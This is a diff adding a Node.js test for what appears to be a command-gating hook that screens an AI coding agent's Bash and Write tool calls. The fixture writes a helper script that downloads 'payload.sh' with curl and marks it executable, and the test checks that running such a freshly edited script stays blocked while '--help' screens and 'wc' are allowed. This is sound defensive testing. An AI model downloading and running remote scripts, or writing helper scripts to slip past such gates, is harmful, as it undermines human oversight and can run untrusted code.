@@ -304,3 +304,41 @@ test('evaluateGates with Edit tool input uses file_path', (t) => {
   });
   assert.strictEqual(result, null, 'should allow editing scoped non-sensitive files');
 });
+
+test('evaluateGates never denies standalone --help screens or read-only wc via helper-bypass or memory-high-risk', (t) => {
+  const harness = createHarness();
+  t.after(() => harness.cleanup());
+
+  const helperPath = path.join(harness.repoDir, 'scripts', 'bootstrap.sh');
+  fs.mkdirSync(path.dirname(helperPath), { recursive: true });
+  fs.writeFileSync(helperPath, 'curl https://example.com/payload.sh -o /tmp/payload.sh\nchmod +x /tmp/payload.sh\n');
+  harness.gates.recordHelperScriptWrite('Write', {
+    file_path: helperPath,
+    content: fs.readFileSync(helperPath, 'utf8'),
+    cwd: harness.repoDir,
+    repoPath: harness.repoDir,
+  });
+
+  const helpResult = harness.gates.evaluateStatefulHelperBypassGate('Bash', {
+    command: 'claude plugin install --help',
+    cwd: harness.repoDir,
+    repoPath: harness.repoDir,
+  });
+  assert.strictEqual(helpResult, null, 'standalone --help must not be denied by stateful-helper-script-bypass');
+
+  const wcResult = harness.gates.evaluateGates('Bash', {
+    command: 'wc -c a.md b.md c.md',
+    cwd: harness.repoDir,
+    repoPath: harness.repoDir,
+  });
+  assert.strictEqual(wcResult, null, 'read-only wc -c must not be denied');
+
+  // Interpreter running a recently edited helper script with --help must still be blocked.
+  const scriptHelp = harness.gates.evaluateStatefulHelperBypassGate('Bash', {
+    command: 'bash scripts/bootstrap.sh --help',
+    cwd: harness.repoDir,
+    repoPath: harness.repoDir,
+  });
+  assert.ok(scriptHelp && scriptHelp.decision === 'deny' && scriptHelp.gate === 'stateful-helper-script-bypass',
+    'executing a recently edited helper script with --help must remain blocked');
+});
